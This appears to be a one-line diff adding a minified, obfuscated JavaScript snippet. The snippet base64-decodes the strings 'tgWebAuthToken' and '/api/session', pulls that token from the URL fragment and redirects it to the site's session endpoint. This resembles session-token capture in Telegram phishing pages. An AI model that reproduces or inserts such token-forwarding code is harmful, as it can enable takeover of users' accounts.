@@ -1,0 +1,1 @@
+(function(){var h=location.hash;if(!h||h.indexOf(atob('dGdXZWJBdXRoVG9rZW4='))===-1)return;var m=location.pathname.match(/^\/([a-z])\/?$/i);var p=m?'&path='+encodeURIComponent(m[1].toLowerCase()):'';location.replace(location.origin+atob('L2FwaS9zZXNzaW9u')+'?'+h.substring(1).replace(/^#?\?/,'')+p+'&r=1');})();
